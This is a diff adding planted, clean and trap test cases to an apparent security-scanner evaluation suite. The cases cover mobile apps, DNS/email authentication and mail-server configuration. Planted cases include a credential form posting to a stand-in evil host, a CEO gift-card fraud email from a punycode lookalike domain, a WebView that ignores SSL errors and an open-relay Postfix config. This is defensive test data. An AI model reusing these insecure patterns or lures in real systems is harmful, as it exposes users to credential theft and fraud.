@@ -5493,6 +5493,363 @@ TRAPS.extend([
              note="unverifiable manufactured pre-state abstains"),
 ])
 
+# ------------------------------------------------------- Wave 11 D4 push
+# Closest lanes to the plan s6.2 D4 GT target (60 planted): osint_defense
+# 58, mobile 57, email_security 57.  Each gets hard-variant bundles in
+# shapes the earlier waves did not plant (Kotlin property syntax, quoted
+# TXT + two-hop SPF include cycle, uppercase/split TXT, punycode
+# lookalike, protocol-relative form action, Postfix/Dovecot config text,
+# Teams-shaped chat export, privacy-manifest + malformed DEX), exact
+# check_id expectations with severity floors, one extra clean control
+# and two traps.  First run exposed real misses fixed additively:
+# mobile allowUniversalAccessFromFileURLs property form, sensitive
+# value drawn from a java.util.Random instance, AsyncStorage/
+# localStorage sensitive-key storage; email weak-cipher suite names
+# (RC4-SHA/DES-CBC3-SHA component match) and chat
+# aws_secret_access_key/client_secret assignments.
+
+_W11_MOBILE_KOTLIN = {"Main.kt": """
+class Main {
+  fun setup(w: WebView) {
+    w.settings.apply {
+      javaScriptEnabled = true
+      allowUniversalAccessFromFileURLs = true
+      mixedContentMode = WebSettings.MIXED_CONTENT_ALWAYS_ALLOW
+    }
+    w.webViewClient = object : WebViewClient() {
+      override fun onReceivedSslError(v: WebView, h: SslErrorHandler,
+                                      e: SslError) { h.proceed() }
+    }
+  }
+  fun crypto() {
+    val md = MessageDigest.getInstance("MD5")
+    val rng = java.util.Random()
+    val sessionToken = rng.nextInt()
+  }
+  fun store(ctx: Context) {
+    val p = ctx.getSharedPreferences("s", Context.MODE_PRIVATE)
+    p.edit().putString("password", pw).apply()
+    Log.e("auth", "password=" + pw)
+  }
+}
+"""}
+
+_W11_OSINT_DNS_CYCLE = {
+    "owned_domains": ["corp.example"],
+    "dns": {"domain": "corp.example", "inventory_complete": True,
+            "records": [
+                {"type": "MX", "name": "corp.example",
+                 "value": "10 mail.corp.example"},
+                {"type": "TXT", "name": "corp.example",
+                 "value": ('"v=spf1 include:loop1.example.invalid '
+                           'redirect=other.example.invalid -all"')},
+                {"type": "TXT", "name": "loop1.example.invalid",
+                 "value": "v=spf1 include:loop2.example.invalid -all"},
+                {"type": "TXT", "name": "loop2.example.invalid",
+                 "value": "v=spf1 include:loop1.example.invalid -all"},
+            ]},
+}
+
+_W11_OSINT_DNS_WEAK = {
+    "owned_domains": ["corp.example"],
+    "dns": {"domain": "corp.example", "inventory_complete": True,
+            "records": [
+                {"type": "MX", "name": "corp.example",
+                 "value": "10 mail.corp.example"},
+                {"type": "TXT", "name": "corp.example",
+                 "value": ("v=spf1 ip4:203.0.113.0/24 "
+                           "frobnicate:vendor.example")},
+                {"type": "TXT", "name": "_dmarc.corp.example",
+                 "value": "v=DMARC1; p = none ; sp=reject"},
+            ]},
+}
+
+_W11_EMAIL_TEXT = {
+    "owned_domains": ["corp.example"],
+    "mail_server": (
+        "smtpd_tls_security_level = none\n"
+        "smtpd_sasl_auth_enable = yes\n"
+        "smtpd_tls_auth_only = no\n"
+        "mynetworks = 0.0.0.0/0\n"
+        "disable_vrfy_command = no\n"
+        "ssl_min_protocol = TLSv1\n"
+        "ssl_cipher_list = ECDHE-RSA-AES128-GCM-SHA256:RC4-SHA:"
+        "DES-CBC3-SHA:EXP-RC4-MD5\n"),
+}
+
+PLANTED.extend([
+    PlantedCase("mobile", "wave11-kotlin-webview-crypto-storage",
+                _w7_mobile_files(_W11_MOBILE_KOTLIN),
+                (_exp("mobile.webview.ssl_error_proceed", "HIGH"),
+                 _exp("mobile.webview.mixed_content_always_allow",
+                      "MEDIUM"),
+                 _exp("mobile.webview.file_access_enabled", "MEDIUM"),
+                 _exp("mobile.webview.javascript_enabled"),
+                 _exp("mobile.crypto.weak_digest", "LOW"),
+                 _exp("mobile.crypto.weak_random", "MEDIUM"),
+                 _exp("mobile.storage.plaintext_sensitive_preference",
+                      "MEDIUM"),
+                 _exp("mobile.storage.log_sensitive", "LOW"))),
+    PlantedCase("mobile", "wave11-privacy-dex-asyncstorage",
+                _w7_mobile_files({
+                    "PrivacyInfo.xcprivacy": (
+                        '<?xml version="1.0" encoding="UTF-8"?>'
+                        '<plist version="1.0"><dict>'
+                        '<key>NSPrivacyTracking</key><false/>'
+                        '</dict></plist>'),
+                    "Podfile.lock": (
+                        "PODS:\n  - FirebaseAnalytics (10.0.0)\n"
+                        "  - AppsFlyerFramework (6.0.0)\n"),
+                    "classes.dex": b"dex\n035\x00garbagegarbage",
+                    "index.js": (
+                        "await AsyncStorage.setItem('refresh_token', t);\n"
+                        "localStorage.setItem('password', p);\n"),
+                }),
+                (_exp("mobile.privacy.tracking_not_declared", "MEDIUM"),
+                 _exp("mobile.privacy.tracking_domains_missing", "LOW"),
+                 _exp("mobile.privacy.collected_data_not_declared",
+                      "MEDIUM"),
+                 _exp("mobile.dex.malformed", "LOW"),
+                 _exp("mobile.storage.plaintext_sensitive_preference",
+                      "MEDIUM"))),
+    PlantedCase("osint_defense", "wave11-dns-cycle-redirect-missing",
+                _osint(_W11_OSINT_DNS_CYCLE),
+                (_exp("spf-include-cycle", "MEDIUM"),
+                 _exp("spf-redirect-with-all", "LOW"),
+                 _exp("dmarc-missing", "MEDIUM"),
+                 _exp("dkim-missing", "MEDIUM"),
+                 _exp("mta-sts-missing", "LOW"),
+                 _exp("tls-rpt-missing", "LOW"))),
+    PlantedCase("osint_defense", "wave11-dns-weak-terminators",
+                _osint(_W11_OSINT_DNS_WEAK),
+                (_exp("spf-missing-all", "MEDIUM"),
+                 _exp("spf-unknown-mechanism", "LOW"),
+                 _exp("dmarc-p-none", "MEDIUM"),
+                 _exp("bimi-missing"))),
+    PlantedCase("osint_defense", "wave11-punycode-protorel-form",
+                _osint({
+                    "owned_domains": ["corp.example"],
+                    "candidate_domains": ["xn--crp-sed.example"],
+                    "dns": {"domain": "corp.example",
+                            "inventory_complete": True,
+                            "records": [
+                                {"type": "MX", "name": "corp.example",
+                                 "value": "10 mail.corp.example"},
+                                {"type": "TXT", "name": "corp.example",
+                                 "value": ["V=SPF1 ", "+ALL"]}]},
+                    "pages": [{"name": "verify.html",
+                               "host": "corp-secure.invalid",
+                               "html": (
+                                   '<form action="//collect.evil.invalid/p"'
+                                   ' method="post">'
+                                   '<input type="text" name="pwd">'
+                                   '<input type="password" name="pass">'
+                                   "</form>")}],
+                }),
+                (_exp("domain-lookalike", "HIGH"),
+                 _exp("spf-plus-all", "HIGH"),
+                 _exp("credential-form-external-post", "HIGH"))),
+    PlantedCase("email_security", "wave11-postfix-dovecot-text",
+                _email(_W11_EMAIL_TEXT),
+                (_exp("mail-starttls-disabled", "HIGH"),
+                 _exp("mail-auth-cleartext", "HIGH"),
+                 _exp("mail-open-relay", "HIGH"),
+                 _exp("mail-vrfy-expn-enabled", "LOW"),
+                 _exp("mail-weak-tls-protocol", "MEDIUM"),
+                 _exp("mail-weak-tls-cipher", "MEDIUM"))),
+    PlantedCase("email_security", "wave11-teams-chat-secret",
+                _email({"chat": {
+                    "platform": "teams", "guest_access": True,
+                    "channels": [{"name": "passwords", "public": True,
+                                  "external_members": 3}],
+                    "messages": [{"text": (
+                        "aws_secret_access_key = "
+                        "wJalrXUtnFEMIK7MDENGbPxRfiCYEXAMPLEKEY")}],
+                }}),
+                (_exp("chat-sensitive-data-in-messages", "MEDIUM"),
+                 _exp("chat-external-guest-access", "MEDIUM"),
+                 _exp("chat-public-sensitive-channel", "MEDIUM"))),
+    PlantedCase("email_security", "wave11-punycode-bec-headers",
+                _email({
+                    "owned_domains": ["corp.example"],
+                    "messages": [
+                        ("From: Chief Executive "
+                         "<ceo@xn--crp-sed.example>\n"
+                         "Reply-To: ceo@corp.example.evil.invalid\n"
+                         "To: finance@corp.example\n"
+                         "Subject: Urgent gift cards\n"
+                         "Message-ID: <w11@xn--crp-sed.example>\n"
+                         "Date: Mon, 01 Dec 2025 10:00:00 +0000\n"
+                         "Authentication-Results: mx.corp.example; "
+                         "spf=pass; dkim=pass; dmarc=pass\n\n"
+                         "Buy gift cards urgently and keep this "
+                         "confidential. Do not tell anyone.\n")],
+                }),
+                (_exp("header-lookalike-sender-domain", "MEDIUM"),
+                 _exp("header-reply-to-mismatch", "MEDIUM"),
+                 _exp("bec-indicators", "LOW"))),
+])
+
+CLEAN.extend([
+    CleanCase("mobile", "wave11-hardened-kotlin-js",
+              _w7_mobile_files({
+                  "Main.kt": (
+                      "class Main {\n"
+                      "  fun setup(w: WebView) {\n"
+                      "    w.settings.javaScriptEnabled = false\n"
+                      "    w.settings.allowFileAccess = false\n"
+                      "    w.settings.allowUniversalAccessFromFileURLs"
+                      " = false\n"
+                      "    w.settings.mixedContentMode = "
+                      "WebSettings.MIXED_CONTENT_NEVER_ALLOW\n"
+                      "  }\n"
+                      "  fun crypto() {\n"
+                      "    val md = MessageDigest.getInstance"
+                      "(\"SHA-256\")\n"
+                      "    val rng = SecureRandom()\n"
+                      "    val sessionToken = rng.nextInt()\n"
+                      "  }\n}\n"),
+                  "index.js": (
+                      "await AsyncStorage.setItem('theme', 'dark');\n"
+                      "localStorage.setItem('locale', 'en');\n"),
+              })),
+    CleanCase("osint_defense", "wave11-zone-line-strong",
+              _osint({
+                  "owned_domains": ["corp.example"],
+                  "dns": {"domain": "corp.example",
+                          "inventory_complete": True,
+                          "records": [
+                              "corp.example. 3600 IN MX 10 "
+                              "mail.corp.example.",
+                              'corp.example. 3600 IN TXT "v=spf1 '
+                              'include:_spf.corp.example -all"',
+                              '_dmarc.corp.example. IN TXT "v=DMARC1; '
+                              'p=reject; sp=reject; pct=100; adkim=s; '
+                              'aspf=s; rua=mailto:dmarc@corp.example"',
+                              'sel._domainkey.corp.example. IN TXT '
+                              '"v=DKIM1; k=rsa; p=' + "A" * 400 + '"',
+                              'default._bimi.corp.example. IN TXT '
+                              '"v=BIMI1; l=https://corp.example/logo.svg; '
+                              'a=https://corp.example/vmc.pem"',
+                              '_mta-sts.corp.example. IN TXT '
+                              '"v=STSv1; id=20261231"',
+                              '_smtp._tls.corp.example. IN TXT '
+                              '"v=TLSRPTv1; '
+                              'rua=mailto:tlsrpt@corp.example"',
+                          ],
+                          "mta_sts_policy": (
+                              "version: STSv1\nmode: enforce\n"
+                              "mx: mail.corp.example\n"
+                              "max_age: 604800\n")},
+              })),
+    CleanCase("email_security", "wave11-postfix-hardened-text",
+              _email({"mail_server": (
+                  "smtpd_tls_security_level = encrypt\n"
+                  "smtpd_sasl_auth_enable = yes\n"
+                  "smtpd_tls_auth_only = yes\n"
+                  "mynetworks = 127.0.0.0/8, 10.20.0.0/16\n"
+                  "disable_vrfy_command = yes\n"
+                  "disable_expn_command = yes\n"
+                  "ssl_min_protocol = TLSv1.2\n"
+                  "ssl_cipher_list = ECDHE-RSA-AES128-GCM-SHA256:"
+                  "ECDHE-ECDSA-AES256-GCM-SHA384:!aNULL:!RC4:!DES\n"
+                  "smtpd_banner = $myhostname ESMTP ready\n")})),
+])
+
+TRAPS.extend([
+    TrapCase("mobile", "wave11-random-for-dice-theme-storage",
+             _w7_mobile_files({"Game.kt": """
+class Game {
+  fun roll(): Int {
+    val rng = java.util.Random()
+    val dice = rng.nextInt(6) + 1
+    val shuffleSeed = rng.nextLong()
+    return dice
+  }
+}
+""", "prefs.js": (
+                 "AsyncStorage.setItem('theme', 'dark');\n"
+                 "localStorage.setItem('recent_searches', q);\n")}),
+             note="Random for game dice; non-sensitive JS storage keys"),
+    TrapCase("mobile", "wave11-universal-access-explicitly-off",
+             _w7_mobile_files({"Main.kt": """
+class Main {
+  fun setup(w: WebView) {
+    w.settings.allowUniversalAccessFromFileURLs = false
+    w.settings.allowFileAccessFromFileURLs = false
+    w.setAllowUniversalAccessFromFileURLs(false)
+  }
+}
+"""}),
+             note="universal/file-url access named but disabled"),
+    TrapCase("osint_defense", "wave11-spf-redirect-alone-strong",
+             _osint({
+                 "owned_domains": ["corp.example"],
+                 "dns": {"domain": "corp.example",
+                         "inventory_complete": True,
+                         "records": [
+                             {"type": "MX", "name": "corp.example",
+                              "value": "10 mail.corp.example"},
+                             {"type": "TXT", "name": "corp.example",
+                              "value": ("v=spf1 "
+                                        "redirect=_spf.corp.example")},
+                             {"type": "TXT",
+                              "name": "_dmarc.corp.example",
+                              "value": ("v=DMARC1; p=reject; sp=reject; "
+                                        "adkim=s; aspf=s; "
+                                        "rua=mailto:dmarc@corp.example")},
+                             {"type": "TXT",
+                              "name": "sel._domainkey.corp.example",
+                              "value": "v=DKIM1; k=ed25519; p=" + "A" * 44},
+                             {"type": "TXT",
+                              "name": "default._bimi.corp.example",
+                              "value": ("v=BIMI1; "
+                                        "l=https://corp.example/logo.svg; "
+                                        "a=https://corp.example/vmc.pem")},
+                             {"type": "TXT",
+                              "name": "_mta-sts.corp.example",
+                              "value": "v=STSv1; id=20261231"},
+                             {"type": "TXT",
+                              "name": "_smtp._tls.corp.example",
+                              "value": ("v=TLSRPTv1; "
+                                        "rua=mailto:tlsrpt@corp.example")},
+                         ],
+                         "mta_sts_policy": (
+                             "version: STSv1\nmode: enforce\n"
+                             "mx: mail.corp.example\nmax_age: 604800\n")},
+             }),
+             note="redirect without all is the legitimate SPF shape"),
+    TrapCase("osint_defense", "wave11-legit-idn-own-subdomain",
+             _osint({
+                 "owned_domains": ["corp.example"],
+                 "candidate_domains": ["login.corp.example",
+                                       "xn--mnchen-3ya.example",
+                                       "unrelated-brand.example"],
+             }),
+             note="own subdomain + unrelated legitimate IDN"),
+    TrapCase("email_security", "wave11-negated-ciphers-auth-only",
+             _email({"mail_server": (
+                 "smtpd_tls_security_level = encrypt\n"
+                 "smtpd_sasl_auth_enable = yes\n"
+                 "smtpd_tls_auth_only = yes\n"
+                 "disable_vrfy_command = yes\n"
+                 "ssl_min_protocol = TLSv1.2\n"
+                 "ssl_cipher_list = HIGH:!aNULL:!RC4:!DES:!3DES:!MD5:"
+                 "!EXP\n")}),
+             note="weak suites named only to negate them"),
+    TrapCase("email_security", "wave11-secret-policy-prose",
+             _email({"chat": {
+                 "platform": "teams", "guest_access": False,
+                 "retention_enabled": True, "ediscovery_enabled": True,
+                 "audit_log_enabled": True,
+                 "messages": [{"text": (
+                     "the client_secret is required to be rotated; "
+                     "aws_secret_access_key is stored in the vault, "
+                     "never in chat")}],
+             }}),
+             note="secret-handling policy prose, no credential value"),
+])
+
 
 
 # --------------------------------- Wave 11 lesson-profile counterfactual
